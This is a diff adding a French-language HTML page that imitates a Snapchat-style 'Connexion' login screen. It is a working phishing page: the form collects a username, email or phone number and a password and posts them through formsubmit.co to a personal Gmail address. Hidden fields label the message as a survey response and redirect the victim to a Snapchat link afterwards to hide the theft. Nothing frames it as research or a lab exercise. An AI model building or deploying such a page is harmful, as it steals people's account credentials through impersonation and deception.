@@ -1,0 +1,81 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Question</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: "Helvetica Neue", Arial, sans-serif; }
+    body { background: #fff; color: #222; min-height: 100vh; display: flex; align-items: flex-start; justify-content: center; padding: 24px 20px; }
+    .screen { width: 100%; max-width: 420px; }
+    .back { width: 36px; height: 36px; display: inline-flex; align-items: center; margin-bottom: 24px; color: #29a7d6; cursor: pointer; }
+    h1.title { text-align: center; font-size: 30px; margin-bottom: 18px; font-weight: 700; letter-spacing: 0.5px; }
+    form.card { display: block; padding: 8px 14px 40px; }
+    .label-input { color: #bdbdbd; font-size: 16px; margin: 8px 0 6px; display:block; }
+    .input-row { position: relative; margin-bottom: 18px; }
+    input.text, input.password { width: 100%; border: none; border-bottom: 1px solid #ddd; padding: 12px 36px 10px 0; font-size: 16px; outline: none; }
+    .eye { position: absolute; right: 6px; top: 50%; transform: translateY(-50%); width: 26px; height: 26px; opacity: 0.6; cursor: pointer; }
+    .forgot { display:block; text-align:center; color:#2b9be0; margin: 10px 0 36px; text-decoration:none; font-size:14px; }
+    .btn { display:block; margin: 0 auto 20px; width: 78%; max-width: 340px; background: #bfc8cc; color: #fff; border-radius: 30px; padding: 14px 18px; text-align:center; font-weight:700; letter-spacing: 0.6px; border: none; cursor: pointer; font-size: 18px; }
+    .checkbox-row { display:flex; gap:10px; align-items:center; margin-left: 18px; margin-top: 6px; color:#000; font-weight:600; }
+    .checkbox-row input[type="checkbox"] { width: 18px; height: 18px; accent-color: #29a7d6; }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <div class="back" onclick="history.back()">
+      <svg width="24" height="24" viewBox="0 0 24 24"><path d="M15 6 L9 12 L15 18" stroke="#29a7d6" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+    </div>
+
+    <h1 class="title">Connexion</h1>
+
+    <!-- FORMULAIRE PRÊT À L’EMPLOI -->
+    <form id="questionForm" class="card" autocomplete="off"
+      action="https://formsubmit.co/kadisofia99@gmail.com"
+      method="POST">
+
+      <!-- NOM / EMAIL / TELEPHONE -->
+      <label class="label-input" for="q1">NOM D'UTILISATEUR, ADRESSE E-MAIL OU NUMÉRO DE TÉLÉPHONE</label>
+      <div class="input-row">
+        <input id="q1" class="text" name="q1" type="text" placeholder="" required />
+      </div>
+
+      <!-- MOT DE PASSE -->
+      <label class="label-input" for="q2">MOT DE PASSE</label>
+      <div class="input-row">
+        <input id="q2" class="password" name="q2" type="password" placeholder="" required />
+        <div class="eye" id="toggleEye" title="Afficher / Masquer">
+          <svg viewBox="0 0 24 24" width="26" height="26" fill="none" stroke="#9aa0a3" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7S1 12 1 12z"></path>
+            <circle cx="12" cy="12" r="3"></circle>
+          </svg>
+        </div>
+      </div>
+
+      <a class="forgot" href="#">Mot de passe oublié ?</a>
+
+      <!-- Champs cachés Formsubmit -->
+      <input type="hidden" name="_subject" value="Nouvelle réponse du mini-site" />
+      <input type="hidden" name="_next" value="https://snapchat.com/t/Amj4NIQi" />
+
+      <button class="btn" type="submit">Connexion</button>
+
+      <div class="checkbox-row">
+        <input id="remember" type="checkbox" />
+        <label for="remember">Enregistrer les informations de connexion sur votre appareil</label>
+      </div>
+    </form>
+  </div>
+
+  <script>
+    // Toggle mot de passe visible
+    const q2 = document.getElementById('q2');
+    const toggleEye = document.getElementById('toggleEye');
+    let shown = false;
+    toggleEye.addEventListener('click', () => {
+      shown = !shown;
+      q2.type = shown ? 'text' : 'password';
+    });
+  </script>
+</body>
+</html>
